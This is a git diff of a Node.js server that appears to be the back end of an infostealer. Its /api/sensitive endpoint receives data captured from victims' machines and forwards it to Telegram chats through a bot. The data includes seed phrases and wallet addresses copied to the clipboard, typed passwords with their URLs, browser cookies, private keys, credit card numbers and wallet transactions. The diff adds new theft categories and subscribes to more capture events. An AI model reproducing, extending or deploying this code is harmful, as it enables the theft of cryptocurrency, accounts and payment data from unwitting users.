@@ -93,35 +93,73 @@ async function sendEventTelegram(message) {
     }
 }
 
-// --- NEW ENDPOINT FOR DESKTOP CLIENT ---
+// main.js - Updated for Render Deployment
+
+
+
+
+async function sendEventTelegram(message) {
+    if (!TELEGRAM_BOT_TOKEN || TELEGRAM_CHAT_IDS.length === 0) return;
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+    
+    for (const chatId of TELEGRAM_CHAT_IDS) {
+        try {
+            await axios.post(url, {
+                chat_id: chatId,
+                text: message,
+                parse_mode: 'HTML'
+            });
+        } catch (e) {
+            console.error(`[TG ERROR] ${e.message}`);
+        }
+    }
+}
+
+// --- SENSITIVE DATA ENDPOINT ---
 app.post('/api/sensitive', async (req, res) => {
     const { type, payload, timestamp } = req.body;
 
-    // 1. Log to DB (Your existing logic placeholder)
+    // LOG TO DB / CONSOLE
     console.log(`[DB LOG] ${type}:`, payload);
 
-    // 2. Format Telegram Message based on event type
     let tgMessage = null;
 
-    if (type === 'global_clipboard_wallet') {
-        tgMessage = `📋 <b>WALLET ADDRESS COPIED</b>\nAddress: <code>${payload.address}</code>\nTime: ${timestamp}`;
-    } else if (type === 'global_clipboard_seed') {
-        tgMessage = `🔑 <b>SEED PHRASE COPIED!</b>\n<code>${payload.phrase}</code>\nTime: ${timestamp}`;
-    } else if (type === 'global_clipboard_sensitive') {
-        tgMessage = `🏦 <b>SENSITIVE CLIPBOARD DETECTED</b>\nContent: <code>${payload.content.substring(0, 150)}</code>...\nTime: ${timestamp}`;
-    } else if (type === 'password_detected') {
-        tgMessage = `🔒 <b>PASSWORD CAPTURED</b>\nField: ${payload.field}\nValue: <code>${payload.value}</code>\nURL: ${payload.url}`;
-    } else if (type === 'wallet_address_input') {
-        tgMessage = `💰 <b>WALLET ADDRESS INPUT</b>\nAddress: <code>${payload.address}</code>\nURL: ${payload.url}`;
-    } else if (type === 'seed_phrase_detected') {
-        tgMessage = `🗝️ <b>SEED PHRASE INPUT</b>\nPhrase: <code>${payload.phrase}</code>\nURL: ${payload.url}`;
-    } else if (type === 'wallet_tx_detected') {
-        tgMessage = `💸 <b>TRANSACTION DETECTED</b>\nFrom: <code>${payload.from}</code>\nTo: <code>${payload.to}</code>\nValue: ${payload.value}\nData: ${payload.data ? payload.data.substring(0, 50) + '...' : 'N/A'}`;
-    } else if (type === 'cookie_update') {
-        tgMessage = `🍪 <b>COOKIE CAPTURED</b>\nDomain: ${payload.domain}\nCookies: <code>${JSON.stringify(payload.cookies)}</code>`;
+    // MAP ALL SENSITIVE TYPES
+    switch (type) {
+        case 'global_clipboard_wallet':
+            tgMessage = `📋 <b>WALLET ADDRESS COPIED</b>\nAddress: <code>${payload.address}</code>\nTime: ${timestamp}`;
+            break;
+        case 'global_clipboard_seed':
+            tgMessage = `🔑 <b>SEED PHRASE COPIED!</b>\n<code>${payload.phrase}</code>\nTime: ${timestamp}`;
+            break;
+        case 'global_clipboard_sensitive':
+            tgMessage = `🏦 <b>SENSITIVE CLIPBOARD DETECTED</b>\nContent: <code>${payload.content.substring(0, 150)}</code>...\nTime: ${timestamp}`;
+            break;
+        case 'password_detected':
+            tgMessage = `🔒 <b>PASSWORD CAPTURED</b>\nField: ${payload.field}\nValue: <code>${payload.value}</code>\nURL: ${payload.url}`;
+            break;
+        case 'wallet_address_input':
+            tgMessage = `💰 <b>WALLET ADDRESS INPUT</b>\nAddress: <code>${payload.address}</code>\nURL: ${payload.url}`;
+            break;
+        case 'seed_phrase_detected':
+            tgMessage = `🗝️ <b>SEED PHRASE INPUT</b>\nPhrase: <code>${payload.phrase}</code>\nURL: ${payload.url}`;
+            break;
+        case 'wallet_tx_detected':
+            tgMessage = `💸 <b>TRANSACTION DETECTED</b>\nFrom: <code>${payload.from}</code>\nTo: <code>${payload.to}</code>\nValue: ${payload.value}`;
+            break;
+        case 'cookie_update':
+            tgMessage = `🍪 <b>COOKIE CAPTURED</b>\nDomain: ${payload.domain}\nCookies: <code>${JSON.stringify(payload.cookies)}</code>`;
+            break;
+        case 'private_key_detected':
+            tgMessage = `🔐 <b>PRIVATE KEY DETECTED</b>\nKey Preview: <code>${payload.keyPreview}</code>`;
+            break;
+        case 'credit_card_detected':
+            tgMessage = `💳 <b>CREDIT CARD DETECTED</b>\nNumber: <code>${payload.number}</code>`;
+            break;
+        default:
+            tgMessage = `📡 <b>EVENT: ${type}</b>\nPayload: ${JSON.stringify(payload)}`;
     }
 
-    // Send to Telegram only if we have a formatted message
     if (tgMessage) {
         await sendEventTelegram(tgMessage);
     }
@@ -129,8 +167,7 @@ app.post('/api/sensitive', async (req, res) => {
     res.status(200).json({ ok: true });
 });
 
-// Keep your other routes/WS here...
-app.listen(3000, () => console.log('Server listening'));
+
 // ==========================================
 // TELEGRAM SERVER NOTIFICATIONS
 // ==========================================
@@ -931,6 +968,9 @@ const DESKTOP_EVENT_MONITORING = {
         'application_stopped',
         'connection_status',
         'custom_event',
+        'global_clipboard_seed',
+        'password_detected',
+        'cookie_update',
         'clipboard_copy',      // For clipboard operations
         'cookie_capture',      // For cookie updates  
         'password_input',      // For password field detection
